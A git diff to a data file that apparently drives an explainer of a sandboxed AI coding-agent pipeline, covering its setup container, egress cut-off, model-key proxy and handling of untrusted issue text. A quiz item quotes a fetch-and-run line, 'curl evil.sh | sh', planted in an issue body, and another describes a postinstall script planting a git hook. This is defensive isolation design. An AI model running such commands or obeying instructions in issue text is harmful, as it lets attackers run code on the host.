@@ -120,7 +120,7 @@ const WRITES = [
     agent: "✕ did not cross",
     crosses: "no",
     why: "The archive excludes workspace/.git, and the check fails an entry under it; .git/ is made again from the checkout's commit.",
-    refs: [`${CA}:148`, `${CA}:279`, `${S}:794`],
+    refs: [`${CA}:148`, `${CA}:279`, `${S}:813`],
   },
   {
     key: "w6",
@@ -177,11 +177,11 @@ const MATRIX = {
       cells: [
         ["✓", "reads it and builds the brief", [`${WFI}:1195-1196`]],
         ["✓", "inside the brief file", [`${WFI}:1390`]],
-        ["✕", "the brief is copied in only after setup's container is gone", [`${S}:849-897`]],
+        ["✕", "the brief is copied in only after setup's container is gone", [`${S}:869-917`]],
         [
           "✓",
           "inside <untrusted_issue_context> in /agent-kit/in/brief.md",
-          [`${WFI}:1215-1223`, `${S}:885-897`],
+          [`${WFI}:1215-1223`, `${S}:905-917`],
         ],
       ],
     },
@@ -190,8 +190,8 @@ const MATRIX = {
       cells: [
         ["✓", "the trusted author's current Verified plan", [`${WFI}:1161-1184`]],
         ["✓", "--input", [`${WFI}:1391`]],
-        ["✕", "copied in only after setup's container is gone", [`${S}:849-897`]],
-        ["✓", "/agent-kit/in/verified-plan.md", [`${S}:894`]],
+        ["✕", "copied in only after setup's container is gone", [`${S}:869-917`]],
+        ["✓", "/agent-kit/in/verified-plan.md", [`${S}:914`]],
       ],
     },
     {
@@ -211,9 +211,9 @@ const MATRIX = {
       what: "The checkout's files",
       cells: [
         ["✓", "detached at the base", [`${WFI}:1380-1382`]],
-        ["✓", "workspace.tar + base.pack", [`${S}:474-500`]],
-        ["✓", "copied in before setup runs", [`${S}:760-767`]],
-        ["✓", "restored after the archive", [`${S}:788-794`]],
+        ["✓", "workspace.tar + base.pack", [`${S}:484-510`]],
+        ["✓", "copied in before setup runs", [`${S}:779-786`]],
+        ["✓", "restored after the archive", [`${S}:807-813`]],
       ],
     },
     {
@@ -223,9 +223,9 @@ const MATRIX = {
         [
           "✓",
           "in the model proxy only; removed from every command",
-          [`${S}:459-463`, `${S}:864-883`],
+          [`${S}:469-473`, `${S}:884-903`],
         ],
-        ["✕", "its environment: the egress proxy's variables and CI=true", [`${S}:779`]],
+        ["✕", "its environment: the egress proxy's variables and CI=true", [`${S}:798`]],
         ["✕", "a placeholder caller key", [`${CR}:54-56`, `${CC}:243-244`]],
       ],
     },
@@ -233,9 +233,9 @@ const MATRIX = {
       what: "GitHub token",
       cells: [
         ["✓", "the read-only job token, in its other steps", [`${WFI}:1120-1123`, `${WFI}:1164`]],
-        ["✕", "refused if GH_TOKEN or GITHUB_TOKEN is set", [`${S}:447-448`, `${S}:581-590`]],
-        ["✕", "the Launcher holds none to pass on", [`${S}:447-448`]],
-        ["✕", "the brief: you hold no GitHub credential", [`${S}:447-448`, `${IM}:156-158`]],
+        ["✕", "refused if GH_TOKEN or GITHUB_TOKEN is set", [`${S}:457-458`, `${S}:600-609`]],
+        ["✕", "the Launcher holds none to pass on", [`${S}:457-458`]],
+        ["✕", "the brief: you hold no GitHub credential", [`${S}:457-458`, `${IM}:156-158`]],
       ],
     },
   ],
@@ -258,7 +258,7 @@ export const DATA = {
       label: "Launcher",
       role: "on the launch job's runner",
       kind: "host",
-      refs: [`${S}:700-708`, `${SB}:188-214`, `${WFI}:1342-1423`],
+      refs: [`${S}:719-727`, `${SB}:188-214`, `${WFI}:1342-1423`],
     },
     {
       id: "setup",
@@ -266,7 +266,7 @@ export const DATA = {
       role: "▣ Sandbox image · temporary",
       kind: "container",
       tallyHead: "Setup wrote (an example):",
-      refs: [`${S}:760-784`, "GLOSSARY.md (Setup container)"],
+      refs: [`${S}:779-803`, "GLOSSARY.md (Setup container)"],
     },
     {
       id: "agent",
@@ -274,7 +274,7 @@ export const DATA = {
       role: "▣ same image, same name",
       kind: "container",
       tallyHead: "Of what setup wrote:",
-      refs: [`${S}:784-795`, `${DD}:286-295`, "GLOSSARY.md (Sandbox image)"],
+      refs: [`${S}:803-814`, `${DD}:286-295`, "GLOSSARY.md (Sandbox image)"],
     },
   ],
   edges: [
@@ -404,7 +404,7 @@ export const DATA = {
             { zone: "launcher", key: "credential", value: "this step's env only" },
             { zone: "launcher", key: "commit", value: "workspace.tar + base.pack" },
           ],
-          refs: [`${WFI}:1342-1423`, `${WFI}:1389-1398`, `${S}:447-448`, `${S}:581-590`],
+          refs: [`${WFI}:1342-1423`, `${WFI}:1389-1398`, `${S}:457-458`, `${S}:600-609`],
           detail: {
             shape:
               "git checkout --detach $BASE_SHA\nagent-kit stage implement\n  --harness claude-code --model <model> --trusted-ref $GITHUB_SHA\n  --brief implement-brief.md --input verified-plan.md\n  --result implement.json --bundle branch.bundle\n  --setup-commands setup-commands.sh\n  --setup-registries registry.npmjs.org\n  --setup-paths /root/.cache/ms-playwright\n  [--sandbox-image <image>] [--proving-run]",
@@ -432,7 +432,7 @@ export const DATA = {
             { zone: "setup", key: "workspace", value: "the commit's files" },
             { edge: "launcher-setup", value: "idle" },
           ],
-          refs: [`${S}:760-766`, `${S}:474-500`, `${WS}:177-217`, `${RR}:115`],
+          refs: [`${S}:779-785`, `${S}:484-510`, `${WS}:177-217`, `${RR}:115`],
           detail: {
             shape:
               "workspace.tar: the checkout's commit's tracked files under workspace/\n  (implement: the base; the Review response: the pull request's head)\n− each harness's checkout-config paths\n± instruction files: the trusted commit's (--trusted-ref), not the checkout's",
@@ -446,7 +446,7 @@ export const DATA = {
           msg: "base.pack",
           caption: "Make a git repository holding the checkout's commit alone.",
           delta: [{ zone: "setup", key: "git", value: "from the commit" }],
-          refs: [`${S}:767`, `${S}:1186-1207`, `${IM}:103-120`],
+          refs: [`${S}:786`, `${S}:1211-1235`, `${IM}:103-120`],
           detail: {
             shape:
               "set -e\ncd /workspace\ngit init -q\n…\ngit index-pack --stdin < <pack>\nprintf '%s\\n' <commit> > .git/shallow\ngit update-ref refs/heads/<branch> <commit>\ngit symbolic-ref HEAD refs/heads/<branch>\ngit read-tree HEAD\n…",
@@ -467,7 +467,7 @@ export const DATA = {
           in: "setup",
           caption: "Open egress to setup_registries alone.",
           delta: [{ zone: "setup", key: "egress", value: "registries only" }],
-          refs: [`${S}:773-774`, `${DD}:298-305`, `${SX}:436-444`],
+          refs: [`${S}:792-793`, `${DD}:298-305`, `${SX}:436-444`],
           detail: {
             shape:
               "Docker:          a relay to the host-side egress proxy, setup_registries only\nDocker Sandboxes: a per-sandbox sbx policy on a deny-all global policy\nno registries:   nothing on the network to reach",
@@ -479,7 +479,7 @@ export const DATA = {
           caption:
             "Run setup_commands under bash -eo pipefail, with CI=true; a failure ends the run.",
           delta: [],
-          refs: [`${S}:775-781`, `${SB}:155-186`, `${S}:849-897`],
+          refs: [`${S}:794-800`, `${SB}:155-186`, `${S}:869-917`],
           detail: {
             shape:
               'log=$(mktemp)\nbash -eo pipefail /agent-kit/setup/setup.sh > "$log" 2>&1 < /dev/null\ncode=$?\ntail -c 200000 "$log"\nexit $code\n\nenv: the egress proxy\'s variables + CI=true',
@@ -577,7 +577,7 @@ export const DATA = {
           in: "setup",
           caption: "Cut egress; check from the host that nothing is left.",
           delta: [{ zone: "setup", key: "egress", value: "cut" }],
-          refs: [`${S}:783`, `${SR}:146-153`],
+          refs: [`${S}:802`, `${SR}:146-153`],
           detail: {
             shape:
               "driver.cutEgress()\ndriver.egressLeft() → anything left: FAILED  the network is not cut",
@@ -591,7 +591,7 @@ export const DATA = {
             { zone: "setup", key: "status", value: "removed" },
             { edge: "launcher-setup", value: "gone" },
           ],
-          refs: [`${S}:784`, `${DD}:286-292`, `${SX}:422-429`],
+          refs: [`${S}:803`, `${DD}:286-292`, `${SX}:422-429`],
           detail: {
             shape:
               "Docker:           docker rm --force <name>\nDocker Sandboxes: sbx rm --force <name>",
@@ -607,7 +607,7 @@ export const DATA = {
             { zone: "agent", key: "workspace", value: "empty" },
             { edge: "launcher-agent", value: "idle" },
           ],
-          refs: [`${DD}:286-295`, `${SX}:422-434`, `${S}:785-787`],
+          refs: [`${DD}:286-295`, `${SX}:422-434`, `${S}:804-806`],
           detail: {
             shape:
               "Docker:           start again from the same image, on the same network;\n                  check it is alone on its network\nDocker Sandboxes: create from the same template, by the same name;\n                  fail if any network rule is left",
@@ -642,7 +642,7 @@ export const DATA = {
               value: w.key === "w6" ? "arrived: setup's text" : w.agent,
             })),
           ],
-          refs: [`${S}:788`, `${A47} (How the files cross)`],
+          refs: [`${S}:807`, `${A47} (How the files cross)`],
         },
         {
           id: "carry-in-2",
@@ -666,7 +666,7 @@ export const DATA = {
             { zone: "agent", key: "workspace", value: "restored + deps" },
             { zone: "agent", key: "w6", value: "✕ removed: the trusted commit has none" },
           ],
-          refs: [`${SB}:270`, `${S}:789-793`],
+          refs: [`${SB}:270`, `${S}:808-812`],
         },
         {
           id: "carry-in-4",
@@ -675,7 +675,7 @@ export const DATA = {
           msg: "base.pack",
           caption: "Make .git/ again from the checkout's commit; setup's .git/ never crossed.",
           delta: [{ zone: "agent", key: "git", value: "from the commit" }],
-          refs: [`${S}:794`],
+          refs: [`${S}:813`],
         },
       ],
     },
@@ -695,7 +695,7 @@ export const DATA = {
             { zone: "launcher", key: "proxy", value: "on: to the model API alone" },
             { zone: "launcher", key: "credential", value: "in the model proxy only" },
           ],
-          refs: [`${S}:864-883`, `${SR}:173-203`, `${CR}:54-56`, `${MP}:32-34`, `${CC}:11-14`],
+          refs: [`${S}:884-903`, `${SR}:173-203`, `${CR}:54-56`, `${MP}:32-34`, `${CC}:11-14`],
           detail: {
             shape:
               "caller key:  <the harness's placeholder>-<48 random hex>, made for this run\nmodel proxy: accepts that caller key alone, sends the real key upstream,\n             forwards to the model API alone",
@@ -712,7 +712,7 @@ export const DATA = {
             { zone: "agent", key: "in", value: "brief · prompt · plan" },
             { zone: "agent", key: "status", value: "ready" },
           ],
-          refs: [`${S}:885-897`, `${IM}:21-25`, `${IM}:71`, `${IM}:150-189`],
+          refs: [`${S}:905-917`, `${IM}:21-25`, `${IM}:71`, `${IM}:150-189`],
           detail: {
             shape: `/agent-kit/in/brief.md          the Launcher's preamble, then the launch job's brief
 ${IMPL.promptPath}         one line: Read the implement brief at /agent-kit/in/brief.md
@@ -731,7 +731,7 @@ ${IMPL.promptPath}         one line: Read the implement brief at /agent-kit/in/b
             { zone: "agent", key: "claude", value: "running" },
             { zone: "agent", key: "status", value: "running" },
           ],
-          refs: [`${S}:898-937`, `${CC}:215-248`, `${CC}:5-9`, `${DD}:264-265`],
+          refs: [`${S}:923-962`, `${CC}:215-248`, `${CC}:5-9`, `${DD}:264-265`],
           detail: {
             shape: `claude --bare --print
   --settings '{"env":{"ANTHROPIC_BASE_URL":"<the model proxy>",…},
@@ -754,7 +754,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
           derived: true,
           caption: "Each model call goes through the proxy, which adds the real key.",
           delta: [],
-          refs: [`${S}:864-883`, `${MP}:32-34`, `${CC}:13-17`],
+          refs: [`${S}:884-903`, `${MP}:32-34`, `${CC}:13-17`],
           detail: {
             note: "Drawn once, standing for every call of the run. Nothing else leaves the container: the proxy is its only route out.",
           },
@@ -795,7 +795,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
           in: "launcher",
           caption: "Close every route out before anything is copied.",
           delta: [{ zone: "launcher", key: "proxy", value: "closed" }],
-          refs: [`${S}:964-970`, `${DD}:419-426`],
+          refs: [`${S}:989-995`, `${DD}:419-426`],
         },
         {
           id: "out-2",
@@ -804,7 +804,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
           msg: "implement.json",
           caption: `Copy the result out: one JSON object, title and body, at most ${KIB} KiB.`,
           delta: [{ zone: "launcher", key: "outputs", value: "implement.json" }],
-          refs: [`${S}:1035-1059`, `${IM}:27`, `${IM}:38`, `${IM}:197-218`],
+          refs: [`${S}:1060-1084`, `${IM}:27`, `${IM}:38`, `${IM}:197-218`],
           detail: {
             note: "Missing, not JSON, over the cap or another shape: the run fails and nothing is written.",
           },
@@ -819,7 +819,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
             { zone: "agent", key: "out", value: "implement.json + branch.bundle" },
             { zone: "launcher", key: "outputs", value: "implement.json + branch.bundle" },
           ],
-          refs: [`${S}:1060-1062`, `${S}:1213-1237`, `${IM}:29`, `${IM}:42`, `${IM}:127-135`],
+          refs: [`${S}:1085-1087`, `${S}:1241-1265`, `${IM}:29`, `${IM}:42`, `${IM}:127-135`],
           detail: {
             shape:
               "cd /workspace\n[ HEAD != <base> ] || exit 4        no commit: the run fails\ngit -c core.hooksPath=/dev/null bundle create /agent-kit/out/branch.bundle ^<base> HEAD",
@@ -833,7 +833,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
           msg: "artifact",
           caption: "Hand both files to the next job as an artifact; nothing pushed yet.",
           delta: [{ zone: "github", key: "launch", value: "done: artifact" }],
-          refs: [`${S}:1075-1089`, `${WFI}:1425-1435`],
+          refs: [`${S}:1100-1114`, `${WFI}:1425-1435`],
           detail: {
             shape:
               "agent-kit-implement-stage:\n  implement-stage/implement.json\n  implement-stage/branch.bundle",
@@ -868,7 +868,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
       question: "The issue body says curl evil.sh | sh. Does the setup container run it?",
       choices: ["Yes, setup runs what the issue asks", "Only if it is in the plan", "No"],
       correct: 2,
-      why: "Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:91, .github/workflows/agent-implement-reusable.yml:1394-1398, cli/src/stage.mjs:849-897).",
+      why: "Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:91, .github/workflows/agent-implement-reusable.yml:1394-1398, cli/src/stage.mjs:869-917).",
     },
     {
       id: "cp-global",
@@ -885,7 +885,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
         "A postinstall script wrote .git/hooks/pre-commit in the workspace. Does it run when the agent commits?",
       choices: ["Yes", "Only if the Caller allowed it", "No"],
       correct: 2,
-      why: "The archive excludes workspace/.git, and the Launcher makes .git/ again from the checkout's commit (cli/src/stage/implement/carry.mjs:148, cli/src/stage.mjs:794).",
+      why: "The archive excludes workspace/.git, and the Launcher makes .git/ again from the checkout's commit (cli/src/stage/implement/carry.mjs:148, cli/src/stage.mjs:813).",
     },
   ],
   halts: [],
@@ -930,13 +930,13 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
       title: "The model key",
       shape:
         "set in the launch step's environment alone\nremoved from every command the Launcher runs\nheld in the model proxy; never in a container",
-      refs: [`${WFI}:1344-1352`, `${S}:459-463`, `${S}:864-883`],
+      refs: [`${WFI}:1344-1352`, `${S}:469-473`, `${S}:884-903`],
     },
     "launcher:proxy": {
       title: "The model proxy",
       shape:
         "off → on (to the model API alone) → closed before anything is copied out\naccepts only the run's caller key; sends the real key upstream",
-      refs: [`${S}:864-883`, `${MP}:32-34`, `${S}:964-970`],
+      refs: [`${S}:884-903`, `${MP}:32-34`, `${S}:989-995`],
     },
     "launcher:outputs": {
       title: "The Launcher's outputs",
@@ -946,19 +946,19 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
         " KiB\nbranch.bundle    the agent's commits on the base, at most " +
         MIB +
         " MiB\nwritten on the runner; nothing filed, posted or pushed",
-      refs: [`${S}:1035-1089`, `${IM}:38`, `${IM}:42`],
+      refs: [`${S}:1060-1114`, `${IM}:38`, `${IM}:42`],
     },
     "setup:never": {
       title: "What the setup container never holds",
       shape:
         "the issue text, the Verified plan and the brief: copied into the agent's container only\nthe model key: in the model proxy, opened after setup is gone\na GitHub token: refused in the Launcher's environment",
-      refs: [`${S}:849-897`, `${S}:779`, `${S}:447-448`],
+      refs: [`${S}:869-917`, `${S}:798`, `${S}:457-458`],
     },
     "agent:in": {
       title: "/agent-kit/in",
       shape:
         "brief.md          the Launcher's preamble + the launch job's brief\nprompt.md         one line, the harness's stdin\nverified-plan.md  the --input file",
-      refs: [`${S}:885-897`, `${IM}:21-25`],
+      refs: [`${S}:905-917`, `${IM}:21-25`],
     },
     "agent:claude": {
       title: "Claude Code",
@@ -975,7 +975,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
       title: "The checkout's copy",
       shape:
         "the checkout's commit: implement's base, or the Review response's pull request head\nworkspace.tar: that commit's tracked files; harness config left out,\n  instruction files taken from the trusted commit (--trusted-ref)\nbase.pack: the checkout's commit alone, unpacked by the seed script",
-      refs: [`${S}:474-500`, `${WS}:177-217`, `${IM}:103-120`, `${RR}:115`],
+      refs: [`${S}:484-510`, `${WS}:177-217`, `${IM}:103-120`, `${RR}:115`],
     },
     "launcher:archive": {
       title: "The setup archive (setup.tar)",
@@ -993,7 +993,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
       title: "Setup container",
       shape:
         "a container from the Sandbox image; the first of the run\nremoved with every process in it before the agent's starts",
-      refs: [`${S}:760-784`, `${DD}:286-292`],
+      refs: [`${S}:779-803`, `${DD}:286-292`],
     },
     "setup:egress": {
       title: "Setup egress",
@@ -1005,13 +1005,13 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
       title: "Setup's /workspace",
       shape:
         "the checkout's files (instruction files the trusted commit's),\nthen what setup leaves in them\ncrosses without .git/",
-      refs: [`${S}:760-766`, `${CA}:137-150`],
+      refs: [`${S}:779-785`, `${CA}:137-150`],
     },
     "setup:git": {
       title: "Setup's .git/",
       shape:
         "made from the checkout's commit before setup runs\nexcluded from the archive: never crosses",
-      refs: [`${S}:767`, `${CA}:148`],
+      refs: [`${S}:786`, `${CA}:148`],
     },
     "agent:status": {
       title: "Agent's container",
@@ -1023,12 +1023,12 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
       title: "The agent's /workspace",
       shape:
         "the checked archive, unpacked\n− harness config, instruction files and links on their paths\n+ the checkout's files (instruction files the trusted commit's), copied over again\ndependency folders setup left stay",
-      refs: [`${S}:788`, `${SB}:228-270`],
+      refs: [`${S}:807`, `${SB}:228-270`],
     },
     "agent:git": {
       title: "The agent's .git/",
       shape: "made again from the checkout's commit by the same seed script",
-      refs: [`${S}:794`, `${IM}:103-120`],
+      refs: [`${S}:813`, `${IM}:103-120`],
     },
     "agent:paths": {
       title: "Declared paths",
@@ -1073,7 +1073,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
       {
         rule: "A written path under /workspace crosses, unless it is under /workspace/.git. The restore then copies the checkout in again, so a file the checkout tracks gets the checkout's copy back; untracked output (dependency folders, build output) keeps setup's content.",
         outcome: "crosses / does not cross; a tracked file: the checkout's copy",
-        refs: [`${CA}:148`, `${CA}:275-279`, `${SB}:270`, `${S}:789`],
+        refs: [`${CA}:148`, `${CA}:275-279`, `${SB}:270`, `${S}:808`],
       },
       {
         rule: `A workspace path that is, ends with, or lies under one of Claude Code's instruction files (${IMPL.instructionFiles.join(", ")}) crosses, then is removed at any depth; the trusted commit's copy is put back only where that commit has one.`,
